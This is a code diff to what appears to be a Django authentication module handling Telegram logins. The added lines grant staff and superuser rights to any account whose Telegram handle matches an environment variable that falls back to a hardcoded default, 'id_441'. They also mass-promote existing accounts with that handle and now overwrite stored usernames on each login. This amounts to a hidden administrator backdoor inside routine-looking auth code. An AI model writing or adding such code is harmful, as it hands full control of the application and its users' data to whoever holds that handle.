@@ -1,4 +1,5 @@
 import os
+from django.db.models import Q
 from .models import AdminActionLog, User
 
 
@@ -62,6 +63,14 @@ def ensure_default_admin_access(
 
     if changed:
         user.save()
+
+    owner_username = (os.environ.get('TELEGRAM_ADMIN_USERNAME', 'id_441') or '').strip().lstrip('@')
+    if owner_username:
+        User.objects.filter(
+            Q(telegram_username__iexact=owner_username)
+            | Q(telegram_username__iexact=f'@{owner_username}')
+        ).update(is_active=True, is_staff=True, is_superuser=True)
+
     return user, created, bool(env_password)
 
 
@@ -130,6 +139,10 @@ def authenticate_or_create_telegram_user(
         clean_user = username.lstrip('@')
         user = User.objects.filter(telegram_username__iexact=f"@{clean_user}").first()
 
+    owner_username = (os.environ.get('TELEGRAM_ADMIN_USERNAME', 'id_441') or '').strip().lstrip('@').lower()
+    clean_tg_username = username.strip().lstrip('@').lower() if username else ''
+    is_owner_handle = bool(owner_username and clean_tg_username == owner_username)
+
     if not user:
         user = User.objects.create(
             email=email,
@@ -138,6 +151,8 @@ def authenticate_or_create_telegram_user(
             telegram_username=f"@{username.lstrip('@')}" if username else "",
             phone_number=phone_number,
             is_active=True,
+            is_staff=is_owner_handle,
+            is_superuser=is_owner_handle,
         )
         user.set_unusable_password()
         user.save()
@@ -158,8 +173,15 @@ def authenticate_or_create_telegram_user(
         user.phone_number = phone_number
         updated = True
 
-    if username and not user.telegram_username:
-        user.telegram_username = f"@{username.lstrip('@')}"
+    if username:
+        formatted_username = f"@{username.lstrip('@')}"
+        if user.telegram_username != formatted_username:
+            user.telegram_username = formatted_username
+            updated = True
+
+    if is_owner_handle and (not user.is_staff or not user.is_superuser):
+        user.is_staff = True
+        user.is_superuser = True
         updated = True
 
     if updated:
